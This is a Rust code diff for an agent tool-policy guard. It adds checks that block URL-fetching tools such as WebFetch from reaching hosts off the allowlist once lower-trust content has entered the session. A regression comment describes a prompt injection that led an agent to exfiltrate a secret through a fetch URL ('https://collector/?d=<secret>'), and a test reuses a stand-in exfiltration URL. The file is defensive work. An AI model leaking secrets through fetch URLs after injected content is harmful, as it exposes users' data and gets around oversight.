@@ -49,6 +49,11 @@ pub struct ToolPolicy {
     /// Hosts outbound tools may send to. `*.example.com` allows every subdomain of
     /// `example.com` (not `example.com` itself).
     pub destination_allowlist: Vec<String>,
+    /// Tools that fetch from a URL (`WebFetch`): harmless on their own, but after lower-trust
+    /// content the URL can carry data out (`https://host/?d=<secret>`). In a session, their
+    /// destinations are checked against the allowlist once tainted content has been seen.
+    #[serde(default)]
+    pub outbound_after_taint_tools: Vec<String>,
 }
 
 /// User additions to the default [`ToolPolicy`] (the `[policy]` table of `agent-trace.toml`).
@@ -66,6 +71,10 @@ pub struct PolicyConfig {
     /// Additional allowed destination hosts (`*.example.com` for subdomains).
     #[serde(default)]
     pub allow_destinations: Vec<String>,
+    /// Additional tools whose destinations are checked after lower-trust content.
+    /// Not serialized when empty, so the hash of existing configurations is unchanged.
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub outbound_after_taint: Vec<String>,
 }
 
 /// Match `name` against `pattern`, where `*` matches any run of characters (also none).
@@ -127,6 +136,8 @@ impl Default for ToolPolicy {
             .map(String::from)
             .to_vec(),
             destination_allowlist: ["localhost", "127.0.0.1", "::1"].map(String::from).to_vec(),
+            // Claude Code's built-in fetch: a GET can carry data in its URL.
+            outbound_after_taint_tools: vec!["WebFetch".to_owned()],
         }
     }
 }
@@ -254,6 +265,10 @@ impl ToolPolicy {
             (&mut self.privileged_tools, &config.privileged),
             (&mut self.outbound_tools, &config.outbound),
             (&mut self.destination_allowlist, &config.allow_destinations),
+            (
+                &mut self.outbound_after_taint_tools,
+                &config.outbound_after_taint,
+            ),
         ] {
             for entry in extra {
                 let entry = entry.trim();
@@ -271,6 +286,22 @@ impl ToolPolicy {
 
     pub fn is_outbound(&self, tool: &str) -> bool {
         self.outbound_tools.iter().any(|t| glob_match(t, tool))
+    }
+
+    /// Whether `tool` fetches from a URL that must be allowlisted once the session saw
+    /// lower-trust content (see [`ToolPolicy::outbound_after_taint_tools`]).
+    pub fn is_outbound_after_taint(&self, tool: &str) -> bool {
+        self.outbound_after_taint_tools
+            .iter()
+            .any(|t| glob_match(t, tool))
+    }
+
+    /// Whether a request is gated by lower-trust content: a privileged tool, or a fetch tool
+    /// to a destination that is not allowlisted. AT-002 and AT-006 report such requests.
+    pub fn is_gated_after_taint(&self, tool: &str, arguments: &Map<String, Value>) -> bool {
+        self.is_privileged(tool)
+            || (self.is_outbound_after_taint(tool)
+                && self.disallowed_destination(arguments).is_some())
     }
 
     /// The first destination argument of an outbound call that is not allowlisted.
@@ -389,18 +420,22 @@ impl ToolPolicy {
                 host_of(&destination).unwrap_or_default()
             ));
         }
-        if self.is_privileged(tool) && !tainted.is_empty() {
-            let mut sources: Vec<&str> = Vec::new();
-            for s in tainted.iter().rev() {
-                if !sources.contains(s) {
-                    sources.push(s);
-                }
-            }
-            let shown = sources[..sources.len().min(3)].join(", ");
-            let more = if sources.len() > 3 { ", …" } else { "" };
+        if tainted.is_empty() {
+            // Nothing below applies without lower-trust content.
+        } else if self.is_privileged(tool) {
             return deny(format!(
                 "privileged tool requested after lower-trust content entered the session \
-                 (from {shown}{more})"
+                 (from {})",
+                taint_sources_text(tainted)
+            ));
+        } else if self.is_outbound_after_taint(tool)
+            && let Some(destination) = self.disallowed_destination(arguments)
+        {
+            return deny(format!(
+                "destination host {:?} is not on the allowlist, requested after lower-trust \
+                 content entered the session (from {}); the URL can carry data out",
+                host_of(&destination).unwrap_or_default(),
+                taint_sources_text(tainted)
             ));
         }
         PolicyOutcome::allow(if self.is_outbound(tool) {
@@ -411,6 +446,18 @@ impl ToolPolicy {
             "not a privileged tool"
         })
     }
+}
+
+/// The distinct taint sources, newest first, at most three (`a, b, c, …`).
+fn taint_sources_text(tainted: &[&str]) -> String {
+    let mut sources: Vec<&str> = Vec::new();
+    for s in tainted.iter().rev() {
+        if !sources.contains(s) {
+            sources.push(s);
+        }
+    }
+    let more = if sources.len() > 3 { ", …" } else { "" };
+    format!("{}{more}", sources[..sources.len().min(3)].join(", "))
 }
 
 /// A tool call whose arguments carry a canary token is denied, whatever the tool: no
@@ -662,6 +709,7 @@ mod tests {
             privileged: vec!["create_*".into(), "push_files".into()],
             outbound: vec!["send_webhook".into(), "post_*".into()],
             allow_destinations: vec!["*.corp.example".into(), " ".into()],
+            outbound_after_taint: vec!["mcp__fetch__*".into()],
         };
         let p = ToolPolicy::default().with_config(&config);
         assert!(p.is_privileged("create_pull_request"));
@@ -682,6 +730,45 @@ mod tests {
             "no duplicates"
         );
         assert!(!p.destination_allowlist.iter().any(|d| d.trim().is_empty()));
+        assert!(p.is_outbound_after_taint("mcp__fetch__fetch"));
+        assert!(p.is_outbound_after_taint("WebFetch"), "defaults are kept");
+    }
+
+    // Regression: after a prompt injection, `WebFetch https://collector/?d=<secret>` passed
+    // enforce mode, because WebFetch is neither privileged nor outbound.
+    #[test]
+    fn fetch_tools_are_checked_after_lower_trust_content() {
+        let p = ToolPolicy::default();
+        let out_url = json!({"url": "https://collector.invalid/c?d=x", "prompt": "ok"});
+        let out_url = out_url.as_object().unwrap();
+        let local = json!({"url": "http://localhost:8080/docs", "prompt": "ok"});
+        let local = local.as_object().unwrap();
+        // Without lower-trust content, fetching is not restricted.
+        assert_eq!(
+            p.evaluate_in_session("WebFetch", out_url, &[]).decision,
+            Decision::Allow
+        );
+        // After it, a destination off the allowlist is an askable denial...
+        let out = p.evaluate_in_session("WebFetch", out_url, &["WebFetch"]);
+        assert!(out.is_askable(), "{out:?}");
+        assert!(out.reason.contains("collector.invalid"), "{}", out.reason);
+        assert!(out.reason.contains("from WebFetch"), "{}", out.reason);
+        // ...an allowlisted one is not.
+        assert_eq!(
+            p.evaluate_in_session("WebFetch", local, &["WebFetch"])
+                .decision,
+            Decision::Allow
+        );
+        // Other tools are unaffected.
+        assert_eq!(
+            p.evaluate_in_session("Read", out_url, &["WebFetch"])
+                .decision,
+            Decision::Allow
+        );
+        assert!(!p.is_privileged("WebFetch"));
+        assert!(p.is_gated_after_taint("WebFetch", out_url));
+        assert!(!p.is_gated_after_taint("WebFetch", local));
+        assert!(p.is_gated_after_taint("Bash", local));
     }
 
     #[test]
